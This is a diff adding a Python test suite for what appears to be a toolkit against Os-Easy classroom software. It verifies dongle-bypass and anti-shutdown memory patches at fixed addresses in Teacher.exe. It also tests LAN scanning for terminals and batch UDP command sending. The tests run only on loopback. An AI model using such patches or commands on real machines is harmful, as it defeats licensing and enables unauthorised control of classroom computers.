+    for key, want_rva in (("dog_callback_stub", 0x18437B), ("dog_no_selfkill", 0x15AB4C)):
+        spec = mem[key]
+        sites = memory.sites_of(spec)
+        assert len(sites) == 1, (key, len(sites))
+        site = sites[0]
+        assert site["rva"] == want_rva, (key, hex(site["rva"]))
+        assert teacher.count(site["anchor"]) == 1, (key, "内存锚点不唯一")
+        at3 = teacher.find(site["anchor"])
+        o3 = site["anchor_off"]
+        assert teacher[at3 + o3:at3 + o3 + len(site["orig"])] == site["orig"]
+
+    rep = verify.report(SAMPLE)
+    assert len(rep["mem"]) == len(tables.MEM_PATCHES)
+
+
+def test_mem_site_rva_matches_anchor():
+    """所有内存补丁站点：样本里 rva 处必须正好是 anchor，rva+anchor_off 处必须是 orig。
+
+    这条测试专门防"锚点起点写成了锚点内部的地址"这类错误（曾导致 ⑨ 第 2 点锚点不匹配）。"""
+    import struct
+    from oseasy_toolkit.patch import memory, tables
+
+    def sections(data):
+        e = struct.unpack_from("<I", data, 0x3C)[0]
+        n = struct.unpack_from("<H", data, e + 6)[0]
+        osz = struct.unpack_from("<H", data, e + 20)[0]
+        out = []
+        for i in range(n):
+            o = e + 24 + osz + i * 40
+            vsize, va, rawsize, rawptr = struct.unpack_from("<IIII", data, o + 8)
+            out.append((va, vsize, rawptr, rawsize))
+        return out
+
+    def r2o(secs, rva):
+        for va, vsize, rawptr, rawsize in secs:
+            if va <= rva < va + max(vsize, rawsize):
+                return rawptr + (rva - va)
+        return None
+
+    checked = 0
+    for spec in tables.MEM_PATCHES:
+        path = os.path.join(SAMPLE, spec["module"])
+        if not os.path.isfile(path):
+            continue
+        data = open(path, "rb").read()
+        secs = sections(data)
+        for site in memory.sites_of(spec):
+            off = r2o(secs, site["rva"])
+            assert off is not None, (spec["key"], hex(site["rva"]), "rva 未映射")
+            got = data[off:off + len(site["anchor"])]
+            assert got == site["anchor"], (
+                "%s site@0x%X: 该地址不是锚点起点，期望 %s 实际 %s"
+                % (spec["key"], site["rva"], site["anchor"].hex(), got.hex()))
+            o2 = off + site["anchor_off"]
+            got2 = data[o2:o2 + len(site["orig"])]
+            assert got2 == site["orig"], (
+                "%s site@0x%X: anchor_off 处不是 orig，期望 %s 实际 %s"
+                % (spec["key"], site["rva"], site["orig"].hex(), got2.hex()))
+            checked += 1
+    assert checked >= 10, checked
+
+
+def test_relocation_aware_patch():
+    """含绝对地址的写入点：按 delta 调整后必须与真实进程观察值一致。"""
+    from oseasy_toolkit.patch import memory, tables
+
+    # CI 实测：Teacher.exe 在 base=0xCA0000 加载时 imm 0x0055A900 -> 0x00DFA900
+    delta = 0x8A0000
+    orig = bytes.fromhex("00a95500")
+    got = memory.apply_relocs(orig, [(0, 4)], delta)
+    assert got == bytes.fromhex("00a9df00"), got.hex()
+    # 新指针 0x005CDA40 同样需要加 delta
+    new = memory.apply_relocs(bytes.fromhex("40da5c00"), [(0, 4)], delta)
+    expect = (0x005CDA40 + delta).to_bytes(4, "little")
+    assert new == expect, new.hex()
+    # delta=0（未重定位）时原样返回
+    assert memory.apply_relocs(orig, [(0, 4)], 0) == orig
+    # shift：relocs 以 orig 为坐标时，anchor 内的同字段要减 shift
+    anchor = bytes.fromhex("c785e4f7ffff00a95500")
+    adj = memory.apply_relocs(anchor, [(0, 4)], delta, shift=6)
+    assert adj == bytes.fromhex("c785e4f7ffff00a9df00"), adj.hex()
+
+    # 反推 delta：内存值 - 文件值
+    actual = bytes.fromhex("c785e4f7ffff00a9c700")
+    assert memory.derive_delta(actual, 6, orig, [(0, 4)]) == 0x720000, "derive_delta"
+    assert memory.derive_delta(orig, 0, orig, [(0, 4)]) == 0
+
+    # 规格里必须标记该重定位字段
+    spec = next(m for m in tables.MEM_PATCHES if m["key"] == "dog_callback_stub")
+    site = memory.sites_of(spec)[0]
+    assert site["relocs"] == [(0, 4)], site["relocs"]
+    # 其它站点不应被误标
+    assert not memory.sites_of(next(m for m in tables.MEM_PATCHES
+                                    if m["key"] == "noshutdown"))[0]["relocs"]
+
+
+
+
+def test_scan_cache():
+    import shutil
+    import tempfile
+    from oseasy_toolkit.services import scan_cache
+
+    old = os.environ.get("OSEASY_CACHE_DIR")
+    tmp = tempfile.mkdtemp(prefix="oseasy_cache_")
+    os.environ["OSEASY_CACHE_DIR"] = tmp
+    try:
+        assert scan_cache.load() is None
+        rows = [{"ip": "10.1.1.1", "mac": "aa:bb:cc:dd:ee:ff", "rtt_ms": 1.5,
+                 "kind": "os-easy", "label": "Os-Easy 终端", "confidence": "高",
+                 "evidence": ["mmpc"], "mmpc": "non-vdi", "liss": None,
+                 "ports": {}, "detail": "9030 应答 non-vdi（本地桌面（非 VDI））"}]
+        path = scan_cache.save(rows, cidr="10.1.1.0/24", mode="udp9030",
+                               timeout=0.5, workers=64)
+        assert os.path.isfile(path)
+        data = scan_cache.load()
+        assert data and data["count"] == 1 and data["cidr"] == "10.1.1.0/24"
+        assert data["rows"][0]["ip"] == "10.1.1.1"
+        got = scan_cache.settings()
+        assert got.get("mode") == "udp9030" and got.get("cidr") == "10.1.1.0/24", got
+        assert "10.1.1.0/24" in scan_cache.describe(data)
+        # 损坏文件不应抛异常
+        with open(path, "w", encoding="utf-8") as fh:
+            fh.write("{ not json")
+        assert scan_cache.load() is None
+        assert scan_cache.settings() == {}
+        scan_cache.save(rows, cidr="10.1.1.0/24", mode="udp9030")
+        assert scan_cache.clear() is True
+        assert scan_cache.load() is None
+    finally:
+        if old is None:
+            os.environ.pop("OSEASY_CACHE_DIR", None)
+        else:
+            os.environ["OSEASY_CACHE_DIR"] = old
+        shutil.rmtree(tmp, ignore_errors=True)
+
+
+def test_scan_modes():
+    """9030/8045 单探测模式：只靠协议应答判定在线，且详情可读。"""
+    from oseasy_toolkit.services import discovery as D
+
+    assert "udp9030" in D.MODES and "udp8045" in D.MODES
+    assert D.explain_mmpc("vdi") == "9030 应答 vdi（VDI 虚拟桌面）"
+    assert D.explain_liss("failed").startswith("8045 应答 failed")
+    assert "LissHelper" in D.explain_liss("failed")
+
+    seen, _th = _udp_echo(19033, b"non-vdi", host="127.0.0.2")
+    rows = D.scan(targets=["127.0.0.2"], mode="udp9030", timeout=1.0, workers=2,
+                  mmpc_port=19033)
+    assert rows and rows[0]["ip"] == "127.0.0.2", rows
+    rec = rows[0]
+    assert rec["evidence"] == ["mmpc"], rec
+    assert rec["rtt_ms"] is None, "9030 模式不应发 ICMP"
+    assert rec["label"] == "Os-Easy 终端" and rec["confidence"] == "高", rec
+    assert "9030 应答 non-vdi" in rec["detail"] and "VDI" in rec["detail"], rec
+    assert D.evidence_text(rec) == "9030"
+    assert D.summarize(rows)["os-easy"] == 1
+    text = D.format_table(rows)
+    assert "Os-Easy 终端" in text and "9030" in text and "127.0.0.2" in text, text
+    assert seen["data"]
+
+    # 未知模式必须报错，避免静默使用错误模式
+    try:
+        D.scan(targets=["127.0.0.2"], mode="nope")
+        raise AssertionError("bad mode should raise")
+    except ValueError:
+        pass
+
+
+def test_batch_concurrency():
+    """并发批量：结果顺序与输入一致，同一目标内步骤仍严格按序。"""
+    from oseasy_toolkit.services import mmpc9030 as S
+
+    hosts = ["127.0.0.1", "127.0.0.2", "127.0.0.3"]
+    for h in hosts:
+        _udp_echo(19034, b"ok", host=h)
+    rows = S.send_many(hosts, {"type": "desktop-type"}, port=19034, timeout=1.5,
+                       want_reply=True, workers=1)
+    assert [h for h, _r in rows] == hosts, rows
+    assert all(r["replies"] and r["replies"][0]["text"] == "ok" for _h, r in rows), rows
+
+    for h in hosts:
+        _udp_echo(19035, b"ok", host=h)
+    rows2 = S.send_many(hosts, {"type": "desktop-type"}, port=19035, timeout=1.5,
+                        want_reply=True, workers=8)
+    assert [h for h, _r in rows2] == hosts, rows2
+    assert all(r["replies"] for _h, r in rows2), rows2
+
+    # 空目标 / 已停止事件
+    assert S.send_many([], {"type": "desktop-type"}) == []
+    ev = threading.Event()
+    ev.set()
+    assert S.send_many(hosts, {"type": "desktop-type"}, port=19035,
+                       stop_event=ev) == []
+
+
+def test_preset_concurrency():
+    from oseasy_toolkit.services import mmpc9030 as S
+
+    preset = {"key": "t", "name": "t", "risk": "低", "gap": 0.0,
+              "steps": [{"type": "desktop-type"}, {"type": "terminal-mac"}]}
+    for h in ("127.0.0.1", "127.0.0.2"):
+        _udp_echo(19037, b"ok", host=h)
+    order = []
+    out = S.run_preset_many(
+        preset, ["127.0.0.1", "127.0.0.2"], port=19037, timeout=1.5, workers=4,
+        on_step=lambda host, idx, step, res: order.append((host, idx)))
+    assert [h for h, _r in out] == ["127.0.0.1", "127.0.0.2"], out
+    for _host, rows in out:
+        assert [s["type"] for s, _r in rows] == ["desktop-type", "terminal-mac"], rows
+    per = {}
+    for host, idx in order:
+        per.setdefault(host, []).append(idx)
+    assert per == {"127.0.0.1": [0, 1], "127.0.0.2": [0, 1]}, per
+
+    ev = threading.Event()
+    ev.set()
+    assert S.run_preset_many(preset, ["127.0.0.1"], port=19037, stop_event=ev) == []
+
+
+def test_reply_early_break():
+    """收到回包后不应再空等满超时（旧实现要等满 timeout，GUI 会假死）。"""
+    from oseasy_toolkit.services import mmpc9030 as S
+
+    ok, _th = _udp_echo(19038, b"vdi", host="127.0.0.1")
+    t0 = time.time()
+    res = S.send_one("127.0.0.1", 19038, {"type": "desktop-type"},
+                     timeout=1.2, want_reply=True, drain=False)
+    fast = time.time() - t0
+    assert res["replies"] and res["replies"][0]["text"] == "vdi", res
+    assert fast < 0.5, "drain=False 用时 %.2fs，仍然在等满超时" % fast
+    assert ok["data"]
+
+    ok2, _th2 = _udp_echo(19039, b"vdi", host="127.0.0.1")
+    t0 = time.time()
+    res2 = S.send_one("127.0.0.1", 19039, {"type": "desktop-type"},
+                      timeout=0.6, want_reply=True, drain=True)
+    slow = time.time() - t0
+    assert res2["replies"], res2
+    assert slow >= 0.5, "drain=True 应保持原来的行为（收满窗口），实测 %.2fs" % slow
+    assert ok2["data"]
+
+def main():
+    check("Python 3.8 语法", test_py38_syntax)
+    check("包导入", test_imports)
+    check("9003 协议字节", test_protocol)
+    check("9030/8045 命令目录", test_catalogs)
+    check("补丁数据表 + 样本校验", test_patch_tables)
+    check("DES/密码算法", test_crypto)
+    check("广播补丁方案", test_broadcast_table)
+    check("9003 教师/学生回环", test_9003_loopback)
+    check("9030 UDP 回环", test_9030_loopback)
+    check("批量目标解析/发送/CLI", test_batch_targets)
+    check("局域网发现与勾选数据", test_discovery)
+    check("扫描结果缓存", test_scan_cache)
+    check("扫描模式(9030/8045 单探测)", test_scan_modes)
+    check("批量并发发送保序", test_batch_concurrency)
+    check("回包早退（不再空等超时）", test_reply_early_break)
+    check("预设并发执行", test_preset_concurrency)
+    check("9030 预设组合", test_presets)
+    check("8045 UDP 回环", test_8045_loopback)
+    check("GUI/CLI 接口完整性", test_gui_cli_api_surface)
+    check("Agent 协议与传输", test_agent_channel)
+    check("Agent 会话生命周期", test_agent_session)
+    check("Agent Python 模式", test_agent_python_mode)
+    check("补丁报告缓存", test_patch_report_cache)
+    check("补丁备份与还原", test_patch_backup_and_restore)
+    check("补丁 CLI 预设", test_patch_cli_presets)
+    check("多写入点补丁", test_patch_multi_site)
+    check("加密狗补丁站点", test_dongle_patch_sites)
+    check("内存站点 rva/锚点一致", test_mem_site_rva_matches_anchor)
+    check("ASLR 重定位感知", test_relocation_aware_patch)
+    print()
+    if failures:
+        print("FAILED %d:" % len(failures))
+        for name, exc in failures:
+            print("  - %s: %r" % (name, exc))
+        return 1
+    print("ALL PASS")
+    return 0
+
+
+if __name__ == "__main__":
+    sys.exit(main())
